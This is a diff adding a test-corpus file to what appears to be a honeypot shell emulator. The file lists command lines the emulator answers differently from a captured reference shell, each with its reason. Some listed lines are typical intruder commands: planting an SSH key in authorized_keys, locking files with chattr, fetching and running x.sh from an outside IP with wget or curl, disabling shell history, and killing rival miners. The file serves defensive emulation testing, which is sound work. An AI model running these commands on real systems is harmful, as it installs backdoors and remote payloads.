@@ -1,0 +1,71 @@
+# Lines of the corpus this shell answers differently from the reference, each
+# with the reason. Written by CORPUS_WRITE_DIFFERENCES=1 (see tests/corpus.rs),
+# which keeps the reasons already given.
+"hostnamectl" # hostnamectl needs systemd, which the capture has not; the emulator answers nothing
+"set | grep -c ." # the shell of the capture has a few more variables than the dialect declares
+"file /bin/ls" # file(1) is not emulated: the line is a miss
+"ls -la /root" # link counts, directory sizes and the capture's own directories are the overlay's and the harness's
+"ls -la ~" # link counts, directory sizes and the capture's own directories are the overlay's and the harness's
+"ifconfig" # interface counters and the neighbour's MAC address are those of each capture run
+"ifconfig -a" # interface counters and the neighbour's MAC address are those of each capture run
+"ifconfig eth0" # interface counters and the neighbour's MAC address are those of each capture run
+"ss -s" # the socket summary of ss -s is not emulated: the line is a miss
+"ping -c 1 8.8.8.8" # ping is not emulated: the line is a miss
+"ps" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps aux" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps -ef" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps -aux" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps x" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps -e -o pid,comm" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps -ef | grep '[s]shd' | awk '{print $2}'" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps aux --sort=-%cpu | head -n 4" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps -eo pid,ppid,%cpu,cmd --sort=-%cpu | head -n 3" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps -p $$ -o comm=" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ps -p 1 -o comm=" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"top -bn1 | head -n 5" # process and load figures are live values; BusyBox top is not emulated on ash
+"top -b -n 1 | head -12" # process and load figures are live values; BusyBox top is not emulated on ash
+"pidof sshd" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"pgrep -f xmrig; echo $?" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"pgrep sshd" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"systemctl status sshd" # the capture ran in a chroot without an init system, where systemctl refuses and service lists the image's scripts; the emulator answers nothing
+"systemctl list-units --type=service | head -3" # the capture ran in a chroot without an init system, where systemctl refuses and service lists the image's scripts; the emulator answers nothing
+"service --status-all" # the capture ran in a chroot without an init system, where systemctl refuses and service lists the image's scripts; the emulator answers nothing
+"ls -la /etc/cron.d /etc/cron.daily" # link counts, directory sizes and the capture's own directories are the overlay's and the harness's
+"cat /proc/1/cmdline | tr '\\0' ' '" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"ls /proc/$$/exe" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEAexample mdrfckr\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~; ls -la .ssh" # link counts, directory sizes and the capture's own directories are the overlay's and the harness's
+"cd ~; chattr -ia .ssh; lockr -ia .ssh" # the capture's overlay file system refuses chattr and prints its own lsattr flags; the emulator behaves as on ext4
+"chattr +i ~/.ssh/authorized_keys; lsattr ~/.ssh/authorized_keys" # the capture's overlay file system refuses chattr and prints its own lsattr flags; the emulator behaves as on ext4
+"chattr -i /etc/passwd; echo $?" # the capture's overlay file system refuses chattr and prints its own lsattr flags; the emulator behaves as on ext4
+"ssh-keygen -t ed25519 -N '' -f /tmp/id -q; ls /tmp/id*" # ssh-keygen key generation is not emulated: the line is a miss
+"service ssh restart" # the capture ran in a chroot without an init system, where systemctl refuses and service lists the image's scripts; the emulator answers nothing
+"systemctl restart sshd" # the capture ran in a chroot without an init system, where systemctl refuses and service lists the image's scripts; the emulator answers nothing
+"systemctl enable x.service" # the capture ran in a chroot without an init system, where systemctl refuses and service lists the image's scripts; the emulator answers nothing
+"cd /tmp && wget http://198.51.100.23/x.sh && chmod +x x.sh && ./x.sh" # wget prints the speed of that transfer
+"curl http://198.51.100.23/x.sh -o /tmp/.x && sh /tmp/.x" # curl's progress meter shows the speed of that transfer
+"curl -s http://198.51.100.23/nothing; echo $?" # the body of a 404 is the remote server's; the fetch hook returns none
+"scp root@198.51.100.23:/tmp/x /tmp/x" # scp is not emulated: the line is a miss
+"perl -e 'print \"ok\\n\"'" # perl is not emulated: the line is a miss
+"apt-get install -y wget" # apt is not emulated: the line is a miss
+"apt update" # apt is not emulated: the line is a miss
+"/bin/busybox ps" # the capture's process list is the container's own (the sandbox shell and timeout); the emulator shows the persona's
+"export HISTFILE=/dev/null HISTSIZE=0; env | grep HIST" # the order of the environment follows bash's and ash's hash tables
+"kill -9 $PPID" # killing the parent ends the capture's sandbox; the emulator has no such process
+"netstat -antp | grep ':3333' | awk '{print $7}' | cut -d/ -f1 | xargs -r kill -9; echo $?" # in that capture run a port of the container's own resolver held ':3333', so xargs ran kill on the '-' of the program column
+"systemctl stop aliyun.service; echo $?" # the capture ran in a chroot without an init system, where systemctl refuses and service lists the image's scripts; the emulator answers nothing
+"find / -perm -4000 -type f 2>/dev/null | sort | head" # the captured tree holds what the harness could record (sub-second times and some set-user-id helpers are missing)
+"find /root -newer /etc/passwd | head" # the captured tree holds what the harness could record (sub-second times and some set-user-id helpers are missing)
+"time sleep 1" # CPU times of the capture run
+"times" # CPU times of the capture run
+"watch -n1 id 2>&1 | head -n 1" # the full-screen watch program is not emulated: the line is a miss
+"tar -xzf /tmp/nonexist.tar.gz" # tar/gzip is not emulated: the line is a miss
+"gzip -d /nonexist.gz" # tar/gzip is not emulated: the line is a miss
+"ls -la /etc/ssh" # link counts, directory sizes and the capture's own directories are the overlay's and the harness's
+"ls -1 /" # link counts, directory sizes and the capture's own directories are the overlay's and the harness's
+"stat /etc/passwd" # inode numbers and device ids are those of the capture's file system
+"stat -c '%i %h %F %A' /etc/hostname" # inode numbers and device ids are those of the capture's file system
+"stat -t /etc/hostname" # inode numbers and device ids are those of the capture's file system
+"file /etc/passwd" # file(1) is not emulated: the line is a miss
+"file /usr/bin/bash" # file(1) is not emulated: the line is a miss
+"file -b /etc/hostname" # file(1) is not emulated: the line is a miss
+"tar -czf /tmp/e.tgz -C /etc hostname && tar -tzf /tmp/e.tgz" # tar/gzip is not emulated: the line is a miss
